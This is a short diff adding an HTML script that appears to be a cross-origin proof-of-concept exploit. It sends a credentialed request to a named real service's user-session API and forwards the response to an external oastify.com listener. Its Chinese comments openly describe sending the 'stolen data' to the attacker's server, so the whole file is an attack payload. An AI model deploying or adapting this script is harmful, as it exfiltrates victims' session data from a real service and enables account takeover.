@@ -1,0 +1,16 @@
+<script>
+    var req = new XMLHttpRequest();
+    req.onload = reqListener;
+    // 1. 修改请求方式为GET (根据接口推测，也可能是POST，需实际测试)
+    req.open('GET', 'https://assist.apps.amap.com/proxy/api/getUserSessions', true);
+    // 2. 设置关键的请求头 Datasetid: 2895
+    req.setRequestHeader('Datasetid', '2895');
+    // 3. 确保发送Cookie等凭证
+    req.withCredentials = true;
+    req.send();
+
+    function reqListener() {
+        // 4. 将窃取到的数据发送到您的监听服务器
+        location = 'http://vpo8elyoylbzqz9rwc4auba5mwsngd42.oastify.com/log?key=' + encodeURIComponent(this.responseText);
+    };
+</script>
